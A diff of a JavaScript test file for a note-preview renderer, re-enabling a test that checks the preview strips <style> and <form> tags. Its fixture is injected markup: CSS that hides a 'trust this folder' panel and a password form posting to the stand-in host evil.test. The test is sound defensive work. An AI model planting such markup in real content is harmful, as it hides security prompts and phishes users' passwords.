@@ -651,7 +651,7 @@ describe("Preview — librerie pesanti caricate solo se servono", () => {
 
 // A note's CSS must not reach the app's own panels (e.g. hide the "trust this folder?" question).
 describe("Preview — stile e moduli scritti in una nota", () => {
-  it.fails("drops <style> and <form>, keeps the text around them", async () => {
+  it("drops <style> and <form>, keeps the text around them", async () => {
     const { container } = show(
       'Prima\n\n<style>.git-panel{display:none}</style>\n\n<form action="https://evil.test"><input type="password"></form>\n\nDopo'
     );
